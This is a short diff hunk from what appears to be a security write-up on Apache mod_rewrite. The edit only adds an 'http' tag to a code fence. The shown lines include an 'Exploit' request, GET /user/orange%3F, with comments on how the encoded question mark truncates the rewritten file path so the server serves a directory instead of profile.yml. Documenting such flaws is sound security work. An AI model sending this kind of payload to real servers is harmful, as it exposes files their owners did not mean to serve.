@@ -32,7 +32,7 @@ RewriteRule "^/user/(.+)$" "/var/user/$1/profile.yml"
 ```
 
 **Exploit:**
-```
+```http
 GET /user/orange%3F HTTP/1.1
 # r->filename becomes /var/user/orange (truncates /profile.yml)
 # Serves the orange directory instead of profile.yml
